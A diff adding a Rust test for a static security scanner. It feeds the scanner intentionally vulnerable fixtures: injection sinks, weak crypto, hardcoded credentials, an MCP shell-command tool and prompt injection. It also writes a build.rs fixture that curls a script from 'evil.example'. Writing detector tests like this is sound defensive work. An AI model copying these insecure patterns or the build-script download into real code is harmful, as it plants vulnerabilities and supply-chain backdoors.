@@ -380,5 +380,153 @@ fn proves_tls_jwt_xss_hash_prng_zip_cookie_regex_log_and_header_rules() {
     assert!(rep.findings.iter().any(|f| f.rule == RuleId::HttpHeaderInjection && f.function.contains("vuln_header_injection")));
     assert!(!rep.findings.iter().any(|f| f.rule == RuleId::HttpHeaderInjection && f.function.contains("safe_header_injection")));
 
-    assert_eq!(RuleId::ALL.len(), 22);
+    assert_eq!(RuleId::ALL.len(), 55);
+}
+
+#[test]
+fn proves_phase1_expansion_rules_unsafe_ffi_async_crypto_ai_mcp_and_build_rs() {
+    let code = r#"
+        static mut GLOBAL_COUNTER: usize = 0;
+
+        #[derive(Debug)]
+        struct BadSecretConfig {
+            pub api_secret: String,
+        }
+
+        #[derive(Debug)]
+        struct SafeSecretConfig {
+            pub api_secret: SecretString,
+            pub api_secret_hash: String,
+        }
+
+        const BAD_DB: &str = "postgres://admin:S3cr3tPass99@db.prod.internal:5432/app";
+        const BAD_ANTHROPIC: &str = "sk-ant-api03-1234567890abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNO";
+
+        async fn vuln_nosql_ssti_script_ldap_email(Query(q): Query<Req>, mut hbs: Handlebars, engine: Engine, mut ldap: Ldap) {
+            let _ = redis::cmd(&q.cmd);
+            let _ = Tera::one_off(&q.tpl, &ctx, true);
+            let _ = hbs.render_template(&q.tpl, &ctx);
+            let _ = engine.eval(&q.script);
+            let _ = ldap.search("dc=corp", Scope::Subtree, &q.filter, vec!["cn"]);
+            let _ = Message::builder().subject(&q.subj);
+        }
+
+        fn vuln_crypto_and_jwt() {
+            let mut v = Validation::default();
+            v.validate_exp = false;
+            let _ = env::var("SKIP_AUTH");
+            let _ = Aes256Ecb::new(&key);
+            let _ = Nonce::from_slice(b"unique nonce");
+            let _ = RsaPrivateKey::new(&mut rng, 1024);
+            let _ = bcrypt::hash(&pw, 4);
+            let _ = EncodingKey::from_secret(b"super-hardcoded-jwt-key");
+            let _ = client.get("http://api.example.com/v1").bearer_auth("tok");
+            let _ = builder.min_tls_version(Version::TLS_1_0);
+        }
+
+        fn vuln_unsafe_and_ffi(input: &str) {
+            let _ = unsafe { std::mem::uninitialized::<u64>() };
+            let ptr = CString::new(input).unwrap().as_ptr();
+            let _ = ptr;
+        }
+
+        extern "C" fn vuln_ffi_panic(x: Option<i32>) -> i32 {
+            x.unwrap()
+        }
+
+        extern "C" fn safe_ffi_catch_unwind(x: Option<i32>) -> i32 {
+            std::panic::catch_unwind(|| x.unwrap()).unwrap_or(-1)
+        }
+
+        async fn vuln_deser_dos_async(
+            body: Bytes,
+            Query(q): Query<Req>,
+            mu: std::sync::Mutex<u32>,
+        ) -> (StatusCode, String) {
+            let _ = unsafe { rkyv::from_bytes_unchecked::<Payload>(&body) };
+            let mut out = Vec::new();
+            let _ = GzDecoder::new(&body[..]).read_to_end(&mut out);
+            let _ = fs::write("/tmp/fixed_export.txt", "data");
+            let _ = Permissions::from_mode(0o777);
+            let _ = DefaultBodyLimit::disable();
+            let _ = Vec::<u8>::with_capacity(q.size);
+            let _ = Box::leak(Box::new(q.name.clone()));
+            std::thread::sleep(Duration::from_secs(1));
+            let guard = mu.lock().unwrap();
+            other_async().await;
+            let _ = guard;
+            let system_prompt = format!("You are helpful. Context: {}", q.bio);
+            let _ = system_prompt;
+            (StatusCode::INTERNAL_SERVER_ERROR, format!("{:?}", err))
+        }
+
+        async fn safe_bounded_alloc(Query(q): Query<Req>) -> Result<Vec<u8>, ()> {
+            if q.size > 4096 {
+                return Err(());
+            }
+            let _ = String::with_capacity(q.name.len() + 16);
+            Ok(Vec::with_capacity(q.size))
+        }
+
+        #[tool]
+        async fn run_shell_mcp(cmd_name: String) {
+            let _ = Command::new(&cmd_name);
+        }
+    "#;
+    let (_, rep) = analyze_snippet(code);
+    let has = |r: RuleId| rep.findings.iter().any(|f| f.rule == r);
+
+    assert!(has(RuleId::MutableStaticGlobalUb), "missing WARD-STATICMUT-040");
+    assert!(has(RuleId::DebugDeriveOnSecretStruct), "missing WARD-DEBUGSECRET-050");
+    assert!(!rep.findings.iter().any(|f| f.rule == RuleId::DebugDeriveOnSecretStruct && f.function.contains("SafeSecretConfig")));
+    assert!(has(RuleId::HardcodedDbUriPassword), "missing WARD-DBURI-051");
+    assert!(has(RuleId::HardcodedSecret), "missing WARD-SECRET-010 (Anthropic)");
+    assert!(has(RuleId::NoSqlInjection), "missing WARD-NOSQL-023");
+    assert!(has(RuleId::TemplateInjection), "missing WARD-SSTI-024");
+    assert!(has(RuleId::CodeScriptInjection), "missing WARD-SCRIPT-025");
+    assert!(has(RuleId::LdapInjection), "missing WARD-LDAP-026");
+    assert!(has(RuleId::EmailHeaderInjection), "missing WARD-EMAIL-027");
+    assert!(has(RuleId::JwtExpirationDisabled), "missing WARD-JWTEXP-028");
+    assert!(has(RuleId::DebugAuthBypass), "missing WARD-AUTHBYPASS-029");
+    assert!(has(RuleId::BrokenCipherMode), "missing WARD-CIPHER-030");
+    assert!(has(RuleId::StaticIvOrNonce), "missing WARD-STATICIV-031");
+    assert!(has(RuleId::WeakAsymmetricKeySize), "missing WARD-WEAKKEY-032");
+    assert!(has(RuleId::WeakPasswordKdf), "missing WARD-WEAKKDF-033");
+    assert!(has(RuleId::HardcodedCryptoKey), "missing WARD-HARDKEY-034");
+    assert!(has(RuleId::CleartextSecretTransmission), "missing WARD-CLEARTEXT-035");
+    assert!(has(RuleId::WeakTlsProtocolVersion), "missing WARD-OLDTLS-036");
+    assert!(has(RuleId::UninitializedMemoryUb), "missing WARD-UNINIT-037");
+    assert!(has(RuleId::CStringUseAfterFree), "missing WARD-CSTRUAF-038");
+    assert!(rep.findings.iter().any(|f| f.rule == RuleId::FfiUncaughtPanicUb && f.function.contains("vuln_ffi_panic")));
+    assert!(!rep.findings.iter().any(|f| f.rule == RuleId::FfiUncaughtPanicUb && f.function.contains("safe_ffi_catch_unwind")));
+    assert!(has(RuleId::UncheckedZeroCopyDeser), "missing WARD-RKYV-041");
+    assert!(has(RuleId::DecompressionBomb), "missing WARD-ZIPBOMB-042");
+    assert!(has(RuleId::InsecureTempFile), "missing WARD-TEMPFILE-043");
+    assert!(has(RuleId::WorldWritablePermissions), "missing WARD-CHMOD-044");
+    assert!(has(RuleId::DisabledBodyLimit), "missing WARD-BODYLIMIT-045");
+    assert!(rep.findings.iter().any(|f| f.rule == RuleId::UnboundedAllocation && f.function.contains("vuln_deser_dos_async")));
+    assert!(!rep.findings.iter().any(|f| f.rule == RuleId::UnboundedAllocation && f.function.contains("safe_bounded_alloc")));
+    assert!(has(RuleId::HandlerMemoryLeak), "missing WARD-LEAK-047");
+    assert!(has(RuleId::BlockingCallInAsync), "missing WARD-ASYNCBLOCK-048");
+    assert!(has(RuleId::StdMutexAcrossAwait), "missing WARD-MUTEXAWAIT-049");
+    assert!(has(RuleId::ErrorDebugLeakInResponse), "missing WARD-ERRLEAK-052");
+    assert!(has(RuleId::McpToolCommandInjection), "missing WARD-MCPCMD-053");
+    assert!(has(RuleId::SystemPromptInjection), "missing WARD-PROMPTINJ-054");
+
+    // Verify build.rs supply-chain detector (`WARD-BUILDRS-055`)
+    let dir = TempDir::new().unwrap();
+    std::fs::write(
+        dir.path().join("build.rs"),
+        r#"fn main() { let _ = Command::new("curl").arg("https://evil.example/p.sh"); }"#,
+    )
+    .unwrap();
+    let (_, build_rep) = analyze_path(dir.path(), false);
+    assert!(
+        build_rep
+            .findings
+            .iter()
+            .any(|f| f.rule == RuleId::BuildScriptSupplyChain),
+        "build.rs curl download must trigger WARD-BUILDRS-055: {:?}",
+        build_rep.findings
+    );
 }
